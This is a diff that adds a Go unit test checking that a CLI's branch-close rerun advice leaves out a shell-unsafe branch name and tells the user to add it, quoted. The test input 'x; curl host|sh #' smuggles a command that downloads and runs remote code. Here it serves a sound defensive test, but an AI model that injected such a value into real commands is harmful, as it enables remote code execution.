@@ -3099,6 +3099,25 @@ func TestRunBranchCloseWithDeps_RerunCommandOmitsUnsafeBranchName(t *testing.T) 
 	}
 }
 
+// #1172: with more than one active branch, close needs the name, so the user is
+// told that the advised command lacks it.
+func TestRunBranchCloseWithDeps_RerunAdviceSaysTheNameIsLeftOut(t *testing.T) {
+	mock := heldCloseMock()
+	mock.openIssues[0].Title = "Branch: x; curl host|sh #"
+	cmd, buf := newTestBranchCmd()
+	opts := &branchCloseOptions{branchName: "x; curl host|sh #", yes: true}
+
+	if err := runBranchCloseWithDeps(cmd, opts, statusUnreadableConfig(), mock); err == nil {
+		t.Fatal("Expected the close to be held")
+	}
+
+	want := "The command leaves out the branch name, which holds characters a shell could act on: " +
+		"if more than one branch is active, add the name, quoted for your shell."
+	if !strings.Contains(buf.String(), want) {
+		t.Errorf("Expected output to contain %q, got %q", want, buf.String())
+	}
+}
+
 func TestRunBranchCloseWithDeps_DryRunSaysTheBranchStaysOpen(t *testing.T) {
 	cmd, buf := newTestBranchCmd()
 	opts := &branchCloseOptions{branchName: "release/v1.2.0", dryRun: true, tag: true}
